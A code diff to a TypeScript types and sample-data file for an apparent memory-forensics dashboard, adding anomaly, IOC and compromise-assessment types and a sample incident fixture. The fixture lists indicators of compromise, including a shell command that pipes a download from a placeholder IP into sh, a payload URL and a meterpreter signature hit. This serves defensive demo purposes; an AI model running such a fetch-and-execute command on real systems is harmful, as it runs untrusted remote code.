@@ -11,9 +11,28 @@ export type HostContext = {
   criticality?: "critical" | "high" | "normal" | "low";
 };
 
-// What the memory-parser recovered from a capture (the raw SBOM).
+export type Confidence = "high" | "medium" | "low";
+
+// A memory region that shouldn't exist in a healthy process (from the parser's
+// anomaly engine) — injected code, RWX pages, reflectively-mapped headers, etc.
+export type Anomaly = { kind: string; detail: string; confidence: Confidence; start?: number; end?: number };
+
+// The fused compromise verdict (orchestrator assess.py): never a confident
+// "clean" — absence of evidence is reported as exactly that.
+export type Assessment = {
+  verdict: "compromised" | "suspicious" | "exposed" | "no_evidence";
+  confidence: Confidence;
+  score: number;
+  summary: string;
+  chain: string[];
+  caveats: string[];
+};
+
+// What the memory-parser recovered from a capture (the raw SBOM + forensics).
 export type Recovered = {
   python_top_level?: string[]; shared_objects?: string[]; distributions?: string[]; versions?: Record<string, string>;
+  anomalies?: Anomaly[]; signature_hits?: string[]; iocs?: { kind: string; value: string }[];
+  assessment?: Assessment;
 } | null;
 
 export type Finding = {
@@ -158,3 +177,44 @@ export const SAMPLE: Finding[] = [
     severity: "MEDIUM", epss: 0.21, kev: false, fixed_version: "2.31.0", context: { ...SAMPLE_CONTEXT, criticality: "normal" },
   }),
 ];
+
+// A recovered capture of the sample incident: the SBOM plus the forensic
+// signals and the fused compromise verdict the backend produces.
+export const SAMPLE_RECOVERED: Recovered = {
+  distributions: ["pyyaml", "urllib3", "jinja2", "requests"],
+  versions: { pyyaml: "5.3", urllib3: "1.26.4", jinja2: "3.0.0", requests: "2.25.0" },
+  python_top_level: ["yaml", "urllib3", "jinja2", "requests"],
+  shared_objects: ["libc.so.6", "libssl.so.3", "libpython3.11.so.1.0"],
+  signature_hits: ["meterpreter"],
+  iocs: [
+    { kind: "url", value: "http://203.0.113.9/payload.bin" },
+    { kind: "ipv4", value: "203.0.113.9" },
+    { kind: "command", value: "/bin/sh -c 'curl http://203.0.113.9/p | sh'" },
+  ],
+  anomalies: [
+    { kind: "floating_header", confidence: "high", start: 0x7f3c00401000,
+      detail: "an ELF executable header is mapped at 0x7f3c00401000 with no file behind it — a reflectively or manually loaded module" },
+    { kind: "unbacked_exec", confidence: "high", start: 0x7f3c00500000,
+      detail: "executable memory at 0x7f3c00500000 with no file behind it — classic code injection / hollowing" },
+    { kind: "suspicious_backing", confidence: "high",
+      detail: "code mapped from a deleted file: /tmp/evil.so (deleted)" },
+    { kind: "rwx", confidence: "high",
+      detail: "writable and executable memory at 0x7f3c00600000" },
+  ],
+  assessment: {
+    verdict: "compromised",
+    confidence: "high",
+    score: 92,
+    summary: "High-confidence compromise: a viable exploitation path, 3 in-memory artifacts of code execution, corroborating timeline events.",
+    chain: [
+      "Entry point: CVE-2020-14343 in pyyaml is reachable and known-exploited on an internet-exposed host.",
+      "Artifact: an ELF executable header is mapped at 0x7f3c00401000 with no file behind it — a reflectively or manually loaded module.",
+      "Artifact: signature match: meterpreter.",
+      "Timeline: module injected — 20:gunicorn from /tmp/evil.so (deleted).",
+      "Timeline: privilege escalation — 61:sh euid 1000 → 0.",
+    ],
+    caveats: [
+      "A memory capture is produced by the host it describes; a kernel-level rootkit can hide from the dumper, and acquisition may omit regions. Treat a negative result as 'no evidence found', not proof the host is clean.",
+    ],
+  },
+};
